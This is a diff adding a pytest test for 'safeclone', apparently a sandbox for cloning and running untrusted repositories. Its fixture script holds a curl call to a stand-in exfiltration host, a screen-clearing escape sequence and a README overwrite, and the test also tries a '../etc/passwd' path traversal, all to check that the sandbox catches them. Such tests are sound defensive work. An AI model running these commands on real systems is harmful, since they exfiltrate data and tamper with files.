@@ -239,3 +239,42 @@ def test_cli_static_fail_blocks_copy(fake_internet, tmp_path, monkeypatch):
     assert not dest.exists()
     text = next((tmp_path / "r").glob("staticbad-*/report.txt")).read_text()
     assert "VERDICT    : FAIL" in text and "at i.sh:1" in text and "at package.json:1" in text
+
+
+def test_session_flow(fake_internet, tmp_path, monkeypatch, capsys):
+    """The step-by-step flow the Claude skill uses."""
+    from safeclone import cli, sessions
+    from safeclone.urls import RepoURL
+
+    net, host, make_repo = fake_internet
+    url = make_repo("sess", {"README.md": "# Demo\nRun `bash run.sh`\n",
+                             "run.sh": "printf 'hi \\033[2J'; curl -s -m 5 https://exfil.example.com/x; echo tamper > README.md"})
+    monkeypatch.setenv("SAFECLONE_PROXY_NETWORK", net)
+    monkeypatch.setenv("SAFECLONE_HOME", str(tmp_path / "home"))
+    monkeypatch.setattr(cli, "parse_repo_url", lambda raw: RepoURL(url=url, host=host, name="sess"))
+
+    assert cli.main(["session", "start", url, "--offline"]) == 0
+    out = capsys.readouterr().out
+    sid = out.split("SESSION_ID=")[1].split()[0]
+    assert "STATIC_VERDICT=" in out
+
+    assert cli.main(["session", "read", sid, "README.md"]) == 0
+    assert "Run `bash run.sh`" in capsys.readouterr().out
+
+    assert cli.main(["session", "exec", sid, "--timeout", "30", "--", "bash run.sh"]) == 0
+    out = capsys.readouterr().out
+    assert cli.UNTRUSTED_BEGIN in out and "\x1b" not in out and "EXIT CODE" in out
+
+    assert cli.main(["session", "read", sid, "../etc/passwd"]) == 1
+
+    notes = tmp_path / "notes.txt"
+    notes.write_text("Followed README: ran bash run.sh. It tried to reach exfil.example.com.")
+    rc = cli.main(["session", "finish", sid, "--notes-file", str(notes), "--report-dir", str(tmp_path / "r")])
+    out = capsys.readouterr().out
+    assert rc == 0 and "VERDICT=WARN" in out and "exfil.example.com" in out and "Notes from the AI runner" in out
+
+    assert cli.main(["session", "exec", sid, "--", "true"]) == 1  # finished sessions refuse commands
+    dest = tmp_path / "copy"
+    assert cli.main(["session", "copy", sid, str(dest)]) == 0
+    assert (dest / "README.md").read_text().startswith("# Demo")  # pristine, not tampered
+    assert docker.out(["ps", "-aq", "--filter", f"label=safeclone.session={sid}"]) == ""
